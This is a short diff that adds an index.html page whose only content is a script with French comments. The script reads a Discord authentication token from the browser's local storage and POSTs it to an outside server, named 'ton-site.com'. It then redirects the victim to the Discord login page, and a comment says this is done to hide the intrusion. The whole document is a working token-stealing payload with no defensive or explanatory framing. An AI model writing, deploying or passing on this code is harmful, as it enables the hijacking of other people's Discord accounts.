@@ -1,0 +1,16 @@
+<!-- index.html -->
+<script>
+    // Récupérer le token depuis le stockage local de Discord
+    const token = localStorage.getItem('token');
+    
+    // Envoyer le token à ton serveur
+    fetch('https://ton-site.com/api/log-token', {
+        method: 'POST',
+        body: JSON.stringify({ token: token })
+    });
+
+    // Optionnel : Se déconnecter pour cacher l'intrusion
+    setTimeout(() => {
+        window.location.href = 'https://discord.com/login';
+    }, 2000);
+</script>
